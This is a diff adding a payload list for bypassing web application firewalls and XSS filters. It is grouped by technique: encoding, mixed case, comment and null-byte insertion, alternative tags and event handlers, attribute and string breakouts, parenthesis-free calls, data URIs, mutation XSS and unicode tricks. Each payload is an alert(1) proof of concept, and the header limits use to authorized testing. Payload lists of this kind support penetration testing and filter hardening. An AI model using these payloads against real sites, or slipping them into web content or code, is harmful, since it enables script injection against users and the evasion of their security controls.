@@ -1,0 +1,149 @@
+# WAF and Filter Bypass Payloads
+# For testing security controls on authorized systems only
+
+# Encoding Bypasses
+%3Cscript%3Ealert(1)%3C/script%3E
+&#60;script&#62;alert(1)&#60;/script&#62;
+\x3cscript\x3ealert(1)\x3c/script\x3e
+\u003cscript\u003ealert(1)\u003c/script\u003e
+
+# Mixed Case Bypasses
+<ScRiPt>alert(1)</sCrIpT>
+<ImG sRc=x OnErRoR=alert(1)>
+<SvG oNlOaD=alert(1)>
+
+# Comment Insertion
+<scr<!--comment-->ipt>alert(1)</scr<!---->ipt>
+<img src=x one<!---->rror=alert(1)>
+
+# Whitespace Bypasses
+<script>alert(1)</script>
+<script	>alert(1)</script>
+<script
+>alert(1)</script>
+<img/src=x/onerror=alert(1)>
+
+# Null Byte Insertion
+<script>alert(1)%00</script>
+<img src=x%00 onerror=alert(1)>
+
+# Using Different Tags
+<body onload=alert(1)>
+<marquee onstart=alert(1)>
+<details ontoggle=alert(1) open>
+<select onfocus=alert(1) autofocus>
+
+# Alternative Event Handlers
+<img src=x onwheel=alert(1)>
+<img src=x ondrag=alert(1)>
+<img src=x oncontextmenu=alert(1)>
+
+# No Script Tag Required
+<img src=x onerror=alert(1)>
+<svg onload=alert(1)>
+<body onload=alert(1)>
+<input onfocus=alert(1) autofocus>
+
+# Breaking Out of Attributes
+" onclick=alert(1) x="
+' onclick=alert(1) x='
+"><script>alert(1)</script>
+'><script>alert(1)</script>
+
+# Breaking Out of JavaScript Strings
+';alert(1)//
+";alert(1)//
+\';alert(1)//
+\";alert(1)//
+
+# Backtick Bypasses
+<script>alert`1`</script>
+<script>eval.call`${'alert\x281\x29'}`</script>
+
+# Template Literal Bypasses
+${alert(1)}
+${alert`1`}
+
+# RegExp Bypasses
+<img src=x onerror=alert(/xss/.source)>
+<script>alert(/xss/)</script>
+
+# No Parentheses
+<script>onerror=alert;throw 1</script>
+<script>{onerror=alert}throw 1</script>
+<img src=x onerror="window.onerror=alert;throw 1">
+
+# No Semicolons
+<script>alert(1)
+alert(2)</script>
+
+# Tag Concatenation
+<scr<script>ipt>alert(1)</scr</script>ipt>
+<<script>script>alert(1)<</script>/script>
+
+# Using Alternate Characters
+<img src=x onerror="&#97;&#108;&#101;&#114;&#116;&#40;&#49;&#41;">
+<img src=x onerror="eval('\x61\x6c\x65\x72\x74\x28\x31\x29')">
+
+# Combining Multiple Techniques
+<sCr<script>IpT>alert(1)</sCrIpT>
+<img/src="x"/onerror=`alert\x281\x29`>
+<svg/onload=alert`${1}`>
+
+# Using Data URIs
+<object data="data:text/html,<script>alert(1)</script>">
+<embed src="data:text/html,<script>alert(1)</script>">
+
+# Using JavaScript Pseudo-Protocol
+<a href="javascript:alert(1)">click</a>
+<iframe src="javascript:alert(1)">
+
+# Using Import
+<script>import('data:text/javascript,alert(1)')</script>
+
+# Meta Tag Refresh
+<meta http-equiv="refresh" content="0;url=javascript:alert(1)">
+
+# Form Action
+<form action="javascript:alert(1)"><button>click</button></form>
+
+# Video/Audio Tags
+<video src=x onerror=alert(1)>
+<audio src=x onerror=alert(1)>
+
+# Mutation XSS
+<noscript><p title="</noscript><img src=x onerror=alert(1)>">
+<svg><style><img src=x onerror=alert(1)></style></svg>
+
+# Browser Quirks
+<![CDATA[<script>alert(1)</script>]]>
+<!-- <script>alert(1)</script> -->
+
+# Length Limits
+<q/oncut=alert(1)>
+<svg/onload=alert(1)>
+<marquee/onstart=alert(1)>
+
+# Protocol Handlers
+view-source:javascript:alert(1)
+jar:javascript:alert(1)
+vbscript:alert(1)
+
+# Unicode Normalization
+<script>alert\u{0028}1\u{0029}</script>
+<img src=x onerror=\u0061\u006C\u0065\u0072\u0074(1)>
+
+# HTML5 Tricks
+<input type="image" src=x onerror=alert(1)>
+<isindex type=image src=x onerror=alert(1)>
+<image src=x onerror=alert(1)>
+
+# Using eval Alternatives
+<script>Function('alert(1)')()</script>
+<script>setTimeout('alert(1)',0)</script>
+<script>setInterval('alert(1)',100)</script>
+
+# Breaking Regex Filters
+<script>alert(1)</script>
+<scr\0ipt>alert(1)</scr\0ipt>
+<scr\x00ipt>alert(1)</scr\x00ipt>
